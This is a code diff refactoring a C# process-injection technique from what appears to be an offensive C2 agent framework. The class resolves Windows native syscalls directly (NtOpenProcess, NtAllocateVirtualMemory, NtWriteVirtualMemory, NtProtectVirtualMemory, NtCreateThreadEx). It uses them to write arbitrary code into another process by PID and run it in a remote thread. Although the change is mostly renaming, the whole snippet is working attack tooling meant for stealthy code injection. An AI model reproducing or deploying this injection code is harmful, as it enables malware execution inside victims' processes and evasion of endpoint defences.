@@ -1,4 +1,4 @@
-﻿using System;
+using System;
 using System.Runtime.InteropServices;
 using ApolloInterop.Classes.Core;
 using ApolloInterop.Interfaces;
@@ -8,15 +8,13 @@ namespace Injection.Techniques.Syscall_x64
 {
     public class NtCreateThreadEx : InjectionTechnique
     {
-        private USysCall64 _syscall;
-
-        private delegate uint NtOpenProcess(
+        private delegate uint NtOpenProcessDelegate(
             ref IntPtr hProcess,
             Win32.ACCESS_MASK dwDesiredAccess,
             ref Win32.OBJECT_ATTRIBUTES ObjectAttributes,
             ref Win32.CLIENT_ID ClientId);
 
-        private delegate uint NtDuplicateObject(
+        private delegate uint NtDuplicateObjectDelegate(
             IntPtr hSourceProcessHandle,
             IntPtr hSourceHandle,
             IntPtr hTargetProcessHandle,
@@ -25,30 +23,30 @@ namespace Injection.Techniques.Syscall_x64
             bool bInheritHandle,
             ulong dwOptions);
 
-        private delegate uint NtClose(IntPtr hObject);
-        
-        private delegate uint NtAllocateVirtualMemory(
+        private delegate uint NtCloseDelegate(IntPtr hObject);
+
+        private delegate uint NtAllocateVirtualMemoryDelegate(
             IntPtr hProcess,
             ref IntPtr lpBaseAddress,
             IntPtr ZeroBits,
             ref UIntPtr RegionSize,
             Win32.AllocationType AllocationType,
             Win32.MemoryProtection Protect);
-        
-        private delegate uint NtProtectVirtualMemory(
+
+        private delegate uint NtProtectVirtualMemoryDelegate(
             IntPtr hProcess,
             ref IntPtr lpBaseAddress,
             ref uint dwLength,
             Win32.MemoryProtection dwDesiredAccess,
             out Win32.MemoryProtection dwOldProtect);
 
-        private delegate uint NtWriteVirtualMemory(
+        private delegate uint NtWriteVirtualMemoryDelegate(
             IntPtr hProcess,
             IntPtr lpBaseAddress,
             byte[] lpBuffer,
             uint dwLength,
             out uint dwBytesWritten);
-        
+
         private delegate uint NtCreateThreadExDelegate(
             out IntPtr hThread,
             Win32.ACCESS_MASK dwDesiredAccess,
@@ -61,14 +59,14 @@ namespace Injection.Techniques.Syscall_x64
             uint SizeOfStackCommit,
             uint SizeOfStackReserve,
             IntPtr lpBuffer);
-        
-        
-        private NtOpenProcess _ntOpenProcess;
-        private NtClose _ntClose;
-        private NtDuplicateObject _ntDuplicateObject;
-        private NtAllocateVirtualMemory _pNtAllocateVirtualMemory;
-        private NtProtectVirtualMemory _pNtProtectVirtualMemory;
-        private NtWriteVirtualMemory _pNtWriteVirtualMemory;
+
+
+        private NtOpenProcessDelegate _ntOpenProcess;
+        private NtCloseDelegate _ntClose;
+        private NtDuplicateObjectDelegate _ntDuplicateObject;
+        private NtAllocateVirtualMemoryDelegate _pNtAllocateVirtualMemory;
+        private NtProtectVirtualMemoryDelegate _pNtProtectVirtualMemory;
+        private NtWriteVirtualMemoryDelegate _pNtWriteVirtualMemory;
         private NtCreateThreadExDelegate _pNtCreateThreadEx;
 
         public NtCreateThreadEx(IAgent agent, byte[] code, int pid)
@@ -119,10 +117,16 @@ namespace Injection.Techniques.Syscall_x64
             {
                 throw new Exception("Must be running in a 64-bit process.");
             }
-            _syscall = new USysCall64(agent);
+
+            ISyscallResolver syscall = agent.GetApi().GetSyscallResolver();
+            if (!syscall.IsAvailable)
+            {
+                throw new Exception("Syscall resolver is not available on this platform.");
+            }
+
             try
             {
-                _ntOpenProcess = _syscall.MarshalNtSyscall<NtOpenProcess>("NtOpenProcess");
+                _ntOpenProcess = syscall.GetSyscall<NtOpenProcessDelegate>("NtOpenProcess");
             }
             catch (Exception ex)
             {
@@ -131,26 +135,27 @@ namespace Injection.Techniques.Syscall_x64
 
             try
             {
-                _ntClose = _syscall.MarshalNtSyscall<NtClose>("NtClose");
-                _pCloseHandle = Marshal.GetDelegateForFunctionPointer(Marshal.GetFunctionPointerForDelegate(_ntClose), typeof(CloseHandle)) as CloseHandle;
+                _ntClose = syscall.GetSyscall<NtCloseDelegate>("NtClose");
+                _pCloseHandle = Marshal.GetDelegateForFunctionPointer(
+                    Marshal.GetFunctionPointerForDelegate(_ntClose), typeof(CloseHandle)) as CloseHandle;
             }
             catch (Exception ex)
             {
                 throw new Exception("Failed to get function pointer for NtClose", ex);
             }
-            
+
             try
             {
-                _ntDuplicateObject = _syscall.MarshalNtSyscall<NtDuplicateObject>("NtDuplicateObject");
+                _ntDuplicateObject = syscall.GetSyscall<NtDuplicateObjectDelegate>("NtDuplicateObject");
             }
             catch (Exception ex)
             {
                 throw new Exception("Failed to get function pointer for NtDuplicateObject", ex);
             }
-            
+
             try
             {
-                _pNtAllocateVirtualMemory = _syscall.MarshalNtSyscall<NtAllocateVirtualMemory>("NtAllocateVirtualMemory");
+                _pNtAllocateVirtualMemory = syscall.GetSyscall<NtAllocateVirtualMemoryDelegate>("NtAllocateVirtualMemory");
             }
             catch (Exception ex)
             {
@@ -159,7 +164,7 @@ namespace Injection.Techniques.Syscall_x64
 
             try
             {
-                _pNtProtectVirtualMemory = _syscall.MarshalNtSyscall<NtProtectVirtualMemory>("NtProtectVirtualMemory");
+                _pNtProtectVirtualMemory = syscall.GetSyscall<NtProtectVirtualMemoryDelegate>("NtProtectVirtualMemory");
             }
             catch (Exception ex)
             {
@@ -168,7 +173,7 @@ namespace Injection.Techniques.Syscall_x64
 
             try
             {
-                _pNtCreateThreadEx = _syscall.MarshalNtSyscall<NtCreateThreadExDelegate>("NtCreateThreadEx");
+                _pNtCreateThreadEx = syscall.GetSyscall<NtCreateThreadExDelegate>("NtCreateThreadEx");
             }
             catch (Exception ex)
             {
@@ -177,7 +182,7 @@ namespace Injection.Techniques.Syscall_x64
 
             try
             {
-                _pNtWriteVirtualMemory = _syscall.MarshalNtSyscall<NtWriteVirtualMemory>("NtWriteVirtualMemory");
+                _pNtWriteVirtualMemory = syscall.GetSyscall<NtWriteVirtualMemoryDelegate>("NtWriteVirtualMemory");
             }
             catch (Exception ex)
             {
@@ -191,7 +196,7 @@ namespace Injection.Techniques.Syscall_x64
             UIntPtr pAllocationSize = new UIntPtr(Convert.ToUInt64(_code.Length));
             Win32.AllocationType allocationType = Win32.AllocationType.Commit | Win32.AllocationType.Reserve;
             Win32.MemoryProtection protection = Win32.MemoryProtection.ReadWrite;
-            uint codeLen = (uint) _code.Length;
+            uint codeLen = (uint)_code.Length;
             try
             {
                 uint ntStatus = _pNtAllocateVirtualMemory(
@@ -205,15 +210,14 @@ namespace Injection.Techniques.Syscall_x64
                 {
                     throw new Exception("Failed to allocate memory for code");
                 }
-                
-                
+
                 ntStatus = _pNtWriteVirtualMemory(
                     _hProcess,
-                    pMemoryAllocation, 
+                    pMemoryAllocation,
                     _code,
                     codeLen,
                     out uint bytesWritten);
-                
+
                 ntStatus = _pNtProtectVirtualMemory(
                     _hProcess,
                     ref pMemoryAllocation,
@@ -224,7 +228,7 @@ namespace Injection.Techniques.Syscall_x64
                 {
                     throw new Exception("Failed to set memory protection");
                 }
-                
+
                 IntPtr hThread = new IntPtr(0);
                 Win32.ACCESS_MASK dwDesiredAccess =
                     Win32.ACCESS_MASK.SPECIFIC_RIGHTS_ALL | Win32.ACCESS_MASK.STANDARD_RIGHTS_ALL;
